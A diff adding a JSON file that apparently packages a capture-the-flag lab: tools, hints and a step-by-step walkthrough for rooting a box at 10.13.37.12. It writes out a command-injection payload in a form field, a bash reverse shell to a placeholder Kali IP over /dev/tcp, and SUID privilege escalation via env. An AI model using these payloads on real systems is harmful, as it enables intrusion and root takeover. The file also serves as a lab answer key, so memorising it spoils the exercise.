@@ -1,0 +1,84 @@
+{
+  "tools": [
+    {
+      "name": "nmap",
+      "use": "find the web port (not 80)",
+      "cmd": "nmap -sT -p- TARGET"
+    },
+    {
+      "name": "curl",
+      "use": "test the form for command injection",
+      "cmd": "curl -s -X POST http://TARGET:8080/ --data-urlencode 'host=127.0.0.1; id'"
+    },
+    {
+      "name": "nc (netcat)",
+      "use": "catch a reverse shell — run on Kali",
+      "cmd": "nc -lvnp 4444"
+    },
+    {
+      "name": "ip",
+      "use": "find your Kali IP for the reverse shell",
+      "cmd": "ip -4 addr show eth0 | grep inet"
+    },
+    {
+      "name": "find",
+      "use": "hunt SUID binaries for privesc",
+      "cmd": "find / -perm -4000 -type f 2>/dev/null"
+    }
+  ],
+  "objectives": [
+    "Identify and exploit OS command injection in a web form.",
+    "Upgrade one-shot command execution to an interactive reverse shell.",
+    "Escalate using a SUID binary (GTFOBins)."
+  ],
+  "concepts": [
+    {
+      "term": "Command injection",
+      "explain": "Untrusted input reaches a shell, letting you append your own commands."
+    },
+    {
+      "term": "Reverse shell",
+      "explain": "The target connects back to a listener you run, giving you an interactive shell."
+    },
+    {
+      "term": "SUID bit",
+      "explain": "A file that runs with its owner's privileges regardless of who starts it."
+    }
+  ],
+  "hints": [
+    {
+      "title": "Find the service",
+      "text": "The web app is not on port 80. Scan all ports; it listens on 8080."
+    },
+    {
+      "title": "Abuse the form",
+      "text": "The diagnostics form runs `ping` on your input. Append a second command with `;` — try `127.0.0.1; id`. If you see `uid=`, you have execution as `netops`."
+    },
+    {
+      "title": "Get a shell",
+      "text": "Start `nc -lvnp 4444` on Kali, then inject a bash reverse shell pointing at your Kali IP (`ip -4 addr show eth0`)."
+    },
+    {
+      "title": "Root it",
+      "text": "Run `find / -perm -4000 -type f 2>/dev/null`. `env` has the SUID bit. GTFOBins: `env /bin/sh -p`."
+    }
+  ],
+  "walkthrough": [
+    {
+      "title": "Scan",
+      "body": "```\nnmap -sT -p- 10.13.37.12\nnmap -sT -sVC -p8080 10.13.37.12\n```\nAn HTTP diagnostics app is on 8080."
+    },
+    {
+      "title": "Confirm injection",
+      "body": "```\ncurl -s -X POST http://10.13.37.12:8080/ --data-urlencode 'host=127.0.0.1; id'\n```\nThe response includes `uid=1000(netops)` — command injection confirmed."
+    },
+    {
+      "title": "Reverse shell",
+      "body": "On Kali:\n```\nnc -lvnp 4444\nip -4 addr show eth0      # note your lab IP, e.g. 10.13.37.x / 172.x\n```\nThen inject (replace IP):\n```\ncurl -s -X POST http://10.13.37.12:8080/ --data-urlencode 'host=x; bash -c \"bash -i >& /dev/tcp/YOUR_KALI_IP/4444 0>&1\"'\n```\nCatch the shell and read `/home/netops/user.txt`."
+    },
+    {
+      "title": "Privilege escalation",
+      "body": "```\nfind / -perm -4000 -type f 2>/dev/null\n```\n`/usr/bin/env` is SUID root. Per GTFOBins:\n```\nenv /bin/sh -p\nid        # uid=0\ncat /root/root.txt\n```"
+    }
+  ]
+}
